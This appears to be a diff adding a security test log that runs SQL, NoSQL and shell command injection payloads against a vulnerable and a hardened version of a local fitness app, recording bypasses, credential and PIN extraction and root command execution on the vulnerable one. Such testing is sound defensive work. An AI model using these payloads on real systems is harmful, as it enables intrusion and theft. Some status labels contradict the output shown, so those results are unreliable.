@@ -1,0 +1,104 @@
+[+] Target healthy at http://127.0.0.1:5000
+======================================================================
+=== SQL Injection test suite against http://127.0.0.1:5000 ===
+    payload reference: payloads/sqli.txt (18 payloads)
+
+[SQLi #1] Authentication bypass  POST /login
+  [  VULN   ] v1 username="admin'--"                                         -> 200 (0.002s) {"message": "login successful", "token": "fake-jwt-for-admin", "user": {"id": 1, "role": "admin", "username": ...
+  [ BLOCKED ] v2 username="admin'--"                                         -> 400 (0.002s) {"error": "invalid input"}
+  [  safe   ] v1 username="' OR '1'='1"                                      -> 401 (0.002s) {"message": "invalid credentials"}
+  [ BLOCKED ] v2 username="' OR '1'='1"                                      -> 400 (0.001s) {"error": "invalid input"}
+  [  VULN   ] v1 username="' OR 1=1--"                                       -> 200 (0.002s) {"message": "login successful", "token": "fake-jwt-for-admin", "user": {"id": 1, "role": "admin", "username": ...
+  [ BLOCKED ] v2 username="' OR 1=1--"                                       -> 400 (0.002s) {"error": "invalid input"}
+  [  safe   ] v1 username="x' OR 'a'='a"                                     -> 401 (0.002s) {"message": "invalid credentials"}
+  [ BLOCKED ] v2 username="x' OR 'a'='a"                                     -> 400 (0.002s) {"error": "invalid input"}
+
+[SQLi #2] UNION / error-based  GET /workouts/search
+  [  safe   ] v1 activity='running'                                          -> 200 (0.002s) {"results": [{"activity": "running", "calories": 320, "duration_min": 30, "id": 1}, {"activity": "running", "c...
+  [ BLOCKED ] v2 activity='running'                                          -> 200 (0.002s) {"results": [{"activity": "running", "calories": 320, "duration_min": 30, "id": 1}, {"activity": "running", "c...
+  [  VULN   ] v1 activity="running' UNION SELECT id,username,"               -> 200 (0.002s) {"results": [{"activity": "admin", "calories": "admin@fittrack.local", "duration_min": "Adm1n!FitTrack", "id":...
+  [ BLOCKED ] v2 activity="running' UNION SELECT id,username,"               -> 400 (0.002s) {"error": "unknown activity"}
+  [  VULN   ] v1 activity="nope' UNION SELECT 1,name,sql,4 FR"               -> 200 (0.002s) {"results": [{"activity": "sqlite_autoindex_users_1", "calories": 4, "duration_min": null, "id": 1}, {"activit...
+  [ BLOCKED ] v2 activity="nope' UNION SELECT 1,name,sql,4 FR"               -> 400 (0.001s) {"error": "unknown activity"}
+  [  VULN   ] v1 activity="running'"                                         -> 500 (0.001s) {"error": "unrecognized token: \"'running''\"", "query": "SELECT id, activity, duration_min, calories FROM wor...
+  [ BLOCKED ] v2 activity="running'"                                         -> 400 (0.001s) {"error": "unknown activity"}
+
+[SQLi #3] Boolean-blind  GET /workouts/<id>
+  [  VULN   ] v1 id='1 AND 1=1'                                              -> 200 (0.002s) {"activity": "running", "duration_min": 30, "id": 1, "notes": "Morning 5k"}
+  [ BLOCKED ] v2 id='1 AND 1=1'                                              -> 404 (0.002s) <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not fo...
+  [  safe   ] v1 id='1 AND 1=2'                                              -> 404 (0.001s) {"error": "not found"}
+  [ BLOCKED ] v2 id='1 AND 1=2'                                              -> 404 (0.001s) <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not fo...
+  [  VULN   ] v1 id='1 OR 1=1'                                               -> 200 (0.002s) {"activity": "running", "duration_min": 30, "id": 1, "notes": "Morning 5k"}
+  [ BLOCKED ] v2 id='1 OR 1=1'                                               -> 404 (0.001s) <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not fo...
+[+] Evidence written to evidence/sqli_results.json
+
+======================================================================
+=== NoSQL Injection test suite against http://127.0.0.1:5000 ===
+    payload reference: payloads/nosqli.json (9 payloads)
+
+[NoSQLi #1] PIN bypass via operators  POST /profile/login
+  [  VULN   ] v1 {'username': 'admin', 'pin': {'$ne': ''}}                   -> 200 (0.001s) {"message": "profile unlocked", "profile": {"api_key": "FT-ADMIN-7f3c9e", "pin": "9931", "plan": "enterprise",...
+  [ BLOCKED ] v2 {'username': 'admin', 'pin': {'$ne': ''}}                   -> 400 (0.001s) {"error": "invalid input"}
+  [  VULN   ] v1 {'username': {'$ne': ''}, 'pin': {'$ne': ''}}               -> 200 (0.001s) {"message": "profile unlocked", "profile": {"api_key": "FT-ADMIN-7f3c9e", "pin": "9931", "plan": "enterprise",...
+  [ BLOCKED ] v2 {'username': {'$ne': ''}, 'pin': {'$ne': ''}}               -> 400 (0.001s) {"error": "invalid input"}
+  [  VULN   ] v1 {'username': 'admin', 'pin': {'$gt': ''}}                   -> 200 (0.001s) {"message": "profile unlocked", "profile": {"api_key": "FT-ADMIN-7f3c9e", "pin": "9931", "plan": "enterprise",...
+  [ BLOCKED ] v2 {'username': 'admin', 'pin': {'$gt': ''}}                   -> 400 (0.001s) {"error": "invalid input"}
+
+[NoSQLi #2] Dump all documents  POST /profile/search
+  [  VULN   ] v1 returned 4 docs                                             -> 200 (0.001s) {"results": [{"api_key": "FT-ADMIN-7f3c9e", "pin": "9931", "plan": "enterprise", "username": "admin", "weight_...
+  [ BLOCKED ] v2 returned 1 docs                                             -> 200 (0.001s) {"results": [{"plan": "premium", "username": "alice"}]}
+  [  VULN   ] v1 returned 4 docs                                             -> 200 (0.001s) {"results": [{"api_key": "FT-ADMIN-7f3c9e", "pin": "9931", "plan": "enterprise", "username": "admin", "weight_...
+  [ BLOCKED ] v2 returned 1 docs                                             -> 200 (0.001s) {"results": [{"plan": "premium", "username": "alice"}]}
+
+[NoSQLi #3] Blind PIN extraction via $regex  (v1 only)
+  [  VULN   ] admin PIN starts with '9'                                      -> 200 (0.001s) {"inferred": "9"}
+  [  VULN   ] admin PIN starts with '99'                                     -> 200 (0.001s) {"inferred": "99"}
+  [  VULN   ] admin PIN starts with '993'                                    -> 200 (0.002s) {"inferred": "993"}
+  [  VULN   ] admin PIN starts with '9931'                                   -> 200 (0.002s) {"inferred": "9931"}
+  [+] Recovered admin PIN via blind regex: '9931'
+[+] Evidence written to evidence/nosqli_results.json
+
+======================================================================
+=== OS Command Injection test suite against http://127.0.0.1:5000 ===
+    payload reference: payloads/cmdi.txt (13 payloads)
+
+[CMDi #1] Shell metacharacters  POST /devices/ping
+  [  VULN   ] v1 host='127.0.0.1'                                            -> 200 (0.003s) {"command": "ping -c 1 -W 1 127.0.0.1", "rc": 127, "stderr": "/bin/sh: 1: ping: not found\n", "stdout": ""}
+  [ BLOCKED ] v2 host='127.0.0.1'                                            -> 200 (0.002s) {"host": "127.0.0.1", "reachable": null}
+  [  VULN   ] v1 host='127.0.0.1; id'                                        -> 200 (0.004s) {"command": "ping -c 1 -W 1 127.0.0.1; id", "rc": 0, "stderr": "/bin/sh: 1: ping: not found\n", "stdout": "uid...
+  [ BLOCKED ] v2 host='127.0.0.1; id'                                        -> 400 (0.001s) {"error": "host must be an IP address"}
+  [  VULN   ] v1 host='127.0.0.1 && whoami'                                  -> 200 (0.003s) {"command": "ping -c 1 -W 1 127.0.0.1 && whoami", "rc": 127, "stderr": "/bin/sh: 1: ping: not found\n", "stdou...
+  [ BLOCKED ] v2 host='127.0.0.1 && whoami'                                  -> 400 (0.001s) {"error": "host must be an IP address"}
+  [  VULN   ] v1 host='127.0.0.1 | uname -a'                                 -> 200 (0.004s) {"command": "ping -c 1 -W 1 127.0.0.1 | uname -a", "rc": 0, "stderr": "/bin/sh: 1: ping: not found\n", "stdout...
+  [ BLOCKED ] v2 host='127.0.0.1 | uname -a'                                 -> 400 (0.002s) {"error": "host must be an IP address"}
+  [  VULN   ] v1 host='$(id)'                                                -> 200 (0.005s) {"command": "ping -c 1 -W 1 $(id)", "rc": 127, "stderr": "/bin/sh: 1: ping: not found\n", "stdout": ""}
+  [ BLOCKED ] v2 host='$(id)'                                                -> 400 (0.002s) {"error": "host must be an IP address"}
+
+[CMDi #2] Time-based blind  (sleep 3 injection, v1)
+  [  VULN   ] v1 sleep-3 -> elapsed 3.007s                                   -> 200 (3.007s) {"elapsed": 3.007}
+
+[CMDi #3] Filename injection  POST /export
+  [ noexec  ] v1 filename='export.csv'                                       -> 200 (0.005s) {"stderr": "", "stdout": "exported export.csv\n"}
+  [  safe   ] v2 filename='export.csv'                                       -> 200 (0.004s) {"message": "exported export.csv"}
+  [  VULN   ] v1 filename='x.csv; id #'                                      -> 200 (0.005s) {"stderr": "", "stdout": "uid=0(root) gid=0(root) groups=0(root)\n"}
+  [ BLOCKED ] v2 filename='x.csv; id #'                                      -> 400 (0.007s) {"error": "invalid filename"}
+  [ noexec  ] v1 filename='x.csv && ls /tmp #'                               -> 200 (0.006s) {"stderr": "", "stdout": "cc-socks\nclaude-0\nclaude-append-system-prompt.txt\nclaude-code-3709506931.diag.log...
+  [ BLOCKED ] v2 filename='x.csv && ls /tmp #'                               -> 400 (0.002s) {"error": "invalid filename"}
+  [ noexec  ] v1 filename='$(whoami).csv'                                    -> 200 (0.007s) {"stderr": "", "stdout": "exported root.csv\n"}
+  [ BLOCKED ] v2 filename='$(whoami).csv'                                    -> 400 (0.002s) {"error": "invalid filename"}
+[+] Evidence written to evidence/cmdi_results.json
+
+======================================================================
+[+] All suites complete. Evidence JSON in evidence/.
